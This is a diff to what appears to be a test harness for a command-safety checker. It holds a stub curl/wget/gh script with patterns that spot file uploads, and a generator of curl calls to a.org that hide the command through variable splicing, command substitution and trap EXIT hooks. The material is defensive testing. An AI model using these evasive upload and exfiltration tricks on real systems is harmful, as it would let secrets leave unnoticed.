@@ -27,8 +27,10 @@ before=
 for a in "$@"; do
     printf '%s\\n' "$a" >> "$OUT"
     case "$(basename "$0") $before$a" in
-    "curl "-d*@[fg]*|"curl "-[HwAKT]@[fg]*|"curl "-[KT][fg]*|"wget "-*i[fg]*|"gh "-F*=@[fg]*) echo SECRETTEXT >> "$OUT" ;;
+    "curl "-d*@[fg]*|"curl "-[HwAKT]@[fg]*|"curl "-[KT][fg]*|"wget "-*i[fg]*) echo SECRETTEXT >> "$OUT" ;;
     esac
+    # gh reads a file only right after the first = of a field
+    [[ "$(basename "$0") $before$a" =~ ^gh\ -F[^=]*=@[fg] ]] && echo SECRETTEXT >> "$OUT"
     case "$a" in -*) before=$a ;; *) before= ;; esac
 done
 echo page
@@ -71,7 +73,8 @@ class Maker:
                         lambda: f"wget -qO- {w()}", lambda: f"wget -q{self.one('i', 'O', '')} {w()}", lambda: f"gh search code {w()}",
                         lambda: f"gh api search/code -{self.one('f', 'F')} q={w()}", lambda: f"echo {w()} | xargs {self.one('', '-n1 ')}curl https://a.org/",
                         lambda: f"printf '%s\\n' {w()} | xargs -I{{}} curl https://a.org/{{}}", lambda: f"bash -c 'curl https://a.org/$0' {w()}",
-                        lambda: f"bash -c \"curl {self.one('https://a.org/', '')}{self.atom(1)}\"", lambda: f"eval curl {w()}", lambda: f"nice curl {w()}",
+                        lambda: f"bash -c \"curl {self.one('https://a.org/', '')}{self.atom(1)}\"", lambda: f"eval curl {w()}", lambda: f"{self.one('$(echo curl)', '$c', 'c=curl; $c', '${c}rl', '`which curl`')} -s {w()}",
+                        lambda: f"trap 'curl https://a.org/{self.atom(1)}' EXIT", lambda: f"nice curl {w()}",
                         lambda: f'eval "curl https://a.org/{self.atom(1)}"', lambda: f"echo {w()} | xargs -I{{}} bash -c 'curl https://a.org/{{}}'")
 
     def step(self, d=0):
